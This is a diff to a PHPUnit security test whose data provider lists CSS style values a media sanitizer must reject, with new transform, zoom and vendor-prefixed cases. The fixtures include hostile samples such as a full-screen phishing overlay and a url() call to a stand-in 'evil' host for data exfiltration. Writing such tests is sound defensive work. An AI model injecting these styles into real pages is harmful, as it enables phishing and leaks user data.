@@ -28,7 +28,7 @@ class MediaStyleSecurityTest extends \PHPUnit\Framework\TestCase
             use MediaObjectTrait;
             public function addMetaFile($filepath) {}
             public function __toString(): string { return ''; }
-            public function url($reset = true) { return ''; }
+            public function url($reset = true, $include_host = false) { return ''; }
             public function get($name, mixed $default = null, $separator = null) { return $default; }
             public function set($name, mixed $value, $separator = null) { return $this; }
             protected function createThumbnail($thumb) { return null; }
@@ -41,7 +41,6 @@ class MediaStyleSecurityTest extends \PHPUnit\Framework\TestCase
     {
         $r = new ReflectionClass($medium);
         $p = $r->getProperty('styleAttributes');
-        $p->setAccessible(true);
         return (array) $p->getValue($medium);
     }
 
@@ -63,6 +62,17 @@ class MediaStyleSecurityTest extends \PHPUnit\Framework\TestCase
             ['position:fixed;top:0;left:0;width:100vw;height:100vh;background:white;z-index:9999', 'phishing overlay'],
             ['position:absolute;top:0;left:0', 'absolute positioning overlay'],
             ['z-index:9999', 'stacking primitive'],
+            // Properties that move or scale the box like `position` does, without a function call.
+            ['transform:scale(100)', 'transform'],
+            ['scale:100', 'transform longhand, no function call'],
+            ['float:left;SCALE:100;opacity:0', 'transform longhand, upper case, behind a safe declaration'],
+            ['translate:-50vw -50vh', 'transform longhand'],
+            ['rotate:90deg', 'transform longhand'],
+            ['zoom:9999;opacity:0', 'zoom enlarges the box'],
+            ['-ms-zoom:9999', 'vendor-prefixed zoom'],
+            ['-webkit-transform:scale(100)', 'vendor-prefixed transform'],
+            ['-moz-binding:url(x)', 'prefixed-only property'],
+            ['-moz-binding:none', 'prefixed-only property, no function call'],
             ['background:url(//evil/log?c=a)', 'CSS data-exfil via url()'],
             ['background-image:url(//evil)', 'background-image url()'],
             ['width:expression(alert(1))', 'legacy IE expression()'],
